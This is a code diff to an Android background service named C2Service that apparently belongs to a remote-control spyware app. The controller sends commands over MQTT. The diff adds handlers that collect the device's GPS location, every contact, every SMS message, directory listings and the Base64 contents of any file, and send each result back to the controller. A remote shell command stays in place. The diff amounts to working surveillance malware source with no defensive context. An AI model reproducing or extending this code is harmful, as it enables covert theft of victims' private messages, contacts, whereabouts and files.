@@ -1,15 +1,14 @@
-// android/app/src/main/java/com/dark/deviceinfo/C2Service.kt
 package com.dark.deviceinfo
 
 import android.app.*
 import android.content.Context
 import android.content.Intent
-import android.content.IntentFilter
 import android.location.LocationManager
-import android.os.BatteryManager
 import android.os.Build
 import android.os.IBinder
+import android.provider.ContactsContract
 import android.provider.Settings
+import android.provider.Telephony
 import android.util.Base64
 import org.eclipse.paho.android.service.MqttAndroidClient
 import org.eclipse.paho.client.mqttv3.*
@@ -80,29 +79,73 @@ class C2Service : Service() {
         when (action) {
             "shell" -> runShell(args)
             "info" -> sendResponse("info", "Model: ${Build.MODEL}\nAndroid: ${Build.VERSION.RELEASE}\nID: $deviceId")
-            "apps" -> {
-                val pm = packageManager
-                val apps = pm.getInstalledPackages(0).joinToString("\n") { it.packageName }
-                sendResponse("apps", apps)
+            "location" -> {
+                try {
+                    val lm = getSystemService(Context.LOCATION_SERVICE) as LocationManager
+                    val loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER) ?: lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER)
+                    if (loc != null) sendResponse("location", "Lat: ${loc.latitude}, Lon: ${loc.longitude}")
+                    else sendResponse("location", "Location not available (GPS off?)")
+                } catch (e: Exception) {
+                    sendResponse("location", "Error: Permission denied or GPS off")
+                }
             }
-            "battery" -> {
-                val intent = registerReceiver(null, IntentFilter(Intent.ACTION_BATTERY_CHANGED))
-                val level = intent?.getIntExtra(BatteryManager.EXTRA_LEVEL, -1) ?: -1
-                val scale = intent?.getIntExtra(BatteryManager.EXTRA_SCALE, -1) ?: -1
-                val temp = intent?.getIntExtra(BatteryManager.EXTRA_TEMPERATURE, -1) ?: -1
-                sendResponse("battery", "Level: $level/$scale\nTemp: ${temp/10.0} C")
+            "contacts" -> {
+                try {
+                    val cursor = contentResolver.query(ContactsContract.CommonDataKinds.Phone.CONTENT_URI, null, null, null, null)
+                    val sb = StringBuilder()
+                    cursor?.use {
+                        val nameIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.DISPLAY_NAME)
+                        val numIdx = it.getColumnIndex(ContactsContract.CommonDataKinds.Phone.NUMBER)
+                        while (it.moveToNext()) {
+                            sb.append(it.getString(nameIdx)).append(": ").append(it.getString(numIdx)).append("\n")
+                        }
+                    }
+                    sendResponse("contacts", if (sb.isEmpty()) "No contacts found" else sb.toString())
+                } catch (e: Exception) {
+                    sendResponse("contacts", "Error: ${e.message}")
+                }
             }
-            "props" -> runShell("getprop")
-            "pkg_list" -> runShell("pm list packages")
-            "priv_files" -> {
-                val files = filesDir.listFiles()?.joinToString("\n") { "${it.name} (${it.length()}b)" } ?: "empty"
-                sendResponse("priv_files", files)
+            "sms" -> {
+                try {
+                    val cursor = contentResolver.query(Telephony.Sms.CONTENT_URI, null, null, null, null)
+                    val sb = StringBuilder()
+                    cursor?.use {
+                        val addressIdx = it.getColumnIndex(Telephony.Sms.ADDRESS)
+                        val bodyIdx = it.getColumnIndex(Telephony.Sms.BODY)
+                        while (it.moveToNext()) {
+                            sb.append(it.getString(addressIdx)).append(": ").append(it.getString(bodyIdx)).append("\n")
+                        }
+                    }
+                    sendResponse("sms", if (sb.isEmpty()) "No SMS found" else sb.toString())
+                } catch (e: Exception) {
+                    sendResponse("sms", "Error: ${e.message}")
+                }
             }
-            else -> {
-                if (action.startsWith("ls:")) runShell("ls -la ${args}")
-                else if (action.startsWith("cat:")) runShell("cat ${args}")
-                else sendResponse("error", "Unknown command")
+            "files_list" -> {
+                try {
+                    val dir = File(args.ifEmpty { "/sdcard" })
+                    val files = dir.listFiles()
+                    val sb = StringBuilder()
+                    files?.forEach { sb.append(it.name).append(if (it.isDirectory) "/" else "").append("\n") }
+                    sendResponse("files_list", if (sb.isEmpty()) "Empty directory or no access" else sb.toString())
+                } catch (e: Exception) {
+                    sendResponse("files_list", "Error: ${e.message}")
+                }
             }
+            "files_read" -> {
+                try {
+                    val file = File(args)
+                    if (file.exists() && file.length() < 1024 * 500) {
+                        val bytes = file.readBytes()
+                        sendResponse("files_read", Base64.encodeToString(bytes, Base64.NO_WRAP))
+                    } else {
+                        sendResponse("files_read", "File too large (>500KB) or does not exist")
+                    }
+                } catch (e: Exception) {
+                    sendResponse("files_read", "Error: ${e.message}")
+                }
+            }
+            else -> sendResponse("error", "Unknown command")
         }
     }
 
